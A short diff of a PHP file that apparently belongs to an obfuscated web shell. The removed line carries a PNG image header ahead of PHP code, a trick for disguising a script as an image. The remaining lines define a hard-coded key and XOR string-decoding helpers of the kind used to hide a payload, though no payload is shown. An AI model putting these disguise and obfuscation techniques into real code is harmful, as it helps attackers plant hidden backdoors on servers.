@@ -1,4 +1,4 @@
-<?php ?>‰PNG<?php
+<?php
 $K='8f3a2b1c';
 function _x($s,$k){$o='';$l=strlen($k);for($i=0;$i<strlen($s);$i++)$o.=chr(ord($s[$i])^ord($k[$i%$l]));return $o;}
 function _s($s){global $K;return _x($s,$K);}
